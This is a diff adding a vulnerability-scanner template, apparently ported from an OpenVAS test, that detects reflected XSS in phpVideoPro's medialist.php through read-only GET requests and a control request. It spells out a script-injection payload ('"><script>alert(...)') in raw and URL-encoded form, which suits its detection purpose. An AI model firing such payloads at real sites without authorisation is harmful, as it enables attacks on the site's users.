@@ -1,0 +1,114 @@
+# phpVideoPro — reflected XSS through the path information of medialist.php
+#
+# medialist.php of phpVideoPro (0.9.7 and earlier) writes the path information of the request into the page without
+# encoding, so a suffix that closes the attribute and adds a script element is returned as live markup.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests). For each of /phpvideopro, /video and the web root:
+#   1. GET {dir}/medialist.php must be a phpVideoPro page ("<Title>phpVideoPro").
+#   2. GET {dir}/medialist.php/"><script>alert(/noctis-<random>/)</script>/ must answer 200 with the script element
+#      verbatim.
+#   3. Control: the same suffix on a random .php script of the same directory must NOT be reflected, so servers that
+#      echo the path of any URL are discarded.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_phpvideopro_51428.nasl (GPL-2.0-only).
+# Improvement over the NVT: a random token instead of a fixed marker, and the control request.
+uid: a4bd0947-8ada-4bca-a188-62d082262d2a
+name: "phpVideoPro medialist.php path information reflected XSS"
+description: |
+  Detects the reflected cross-site scripting through the path information of medialist.php of phpVideoPro 0.9.7 and
+  earlier.
+
+  For /phpvideopro, /video and the web root, the test first requires medialist.php to be a phpVideoPro page. It then
+  requests medialist.php with a path suffix that closes the attribute and adds a script element carrying a random
+  token, and reports the vulnerability when the reply is a 200 containing that element with its angle brackets and
+  quotes unescaped. A control request sends the same suffix to a random .php script of the same directory; a server that
+  reflects it as well is only echoing the path and is not reported. Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [phpvideopro, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis-" + rand_hex(6);
+      #{ tag: "\"><script>alert(/" + m + "/)</script>", enc: "%22%3E%3Cscript%3Ealert(/" + m + "/)%3C/script%3E/", ctl: "/" + "noctis" + rand_hex(8) + ".php" }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["/phpvideopro", "/video", ""]
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-v
+    action: set_var
+    var_name: v
+    var_value: {ok: false}
+
+  - id: gate
+    action: http_request
+    method: GET
+    path: "{{base}}/medialist.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{base}}/medialist.php/{{sc.enc}}"
+    port: "{{port}}"
+    condition: 'page.status == 200 && type_of(page.body) == "string" && stridx(tolower(page.body), "<title>phpvideopro") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{base}}{{sc.ctl}}/{{sc.enc}}"
+    port: "{{port}}"
+    condition: 'resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: resp.status == 200 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && type_of(ctl.body) == "string" && ctl.status > 0 && stridx(ctl.body, sc.tag) < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "phpVideoPro medialist.php path information reflected XSS"
+        description: "A request to {{base}}/medialist.php with a script element appended to the path returned it with its markup unescaped (the same suffix on a random script was not reflected): the path information is reflected and the page is open to cross-site scripting."
+        remediation: "Update phpVideoPro to a release that encodes the path information in medialist.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{base}}/medialist.php/\"><script>alert(/noctis-token/)</script>/ on port {{port}} reflected the script element unescaped on a phpVideoPro page; the same suffix on a random script was not reflected"
+      stop: true
